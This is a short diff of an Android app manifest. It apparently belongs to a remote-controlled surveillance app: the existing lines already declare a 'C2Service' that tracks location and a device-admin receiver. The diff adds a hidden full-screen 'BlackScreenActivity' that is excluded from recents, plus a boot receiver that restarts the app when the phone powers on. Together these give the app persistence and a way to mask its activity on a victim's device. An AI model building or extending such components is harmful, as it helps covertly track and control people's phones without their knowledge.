@@ -16,7 +16,13 @@
                 <category android:name="android.intent.category.LAUNCHER" />
             </intent-filter>
         </activity>
+        <activity android:name=".BlackScreenActivity" android:excludeFromRecents="true" android:launchMode="singleInstance" android:theme="@android:style/Theme.NoTitleBar.Fullscreen" />
         <service android:name=".C2Service" android:foregroundServiceType="location" />
+        <receiver android:name=".BootReceiver" android:enabled="true" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+            </intent-filter>
+        </receiver>
         <receiver android:name=".MyDeviceAdmin" android:permission="android.permission.BIND_DEVICE_ADMIN" android:exported="true">
             <meta-data android:name="android.app.device_admin" android:resource="@xml/device_admin" />
             <intent-filter>
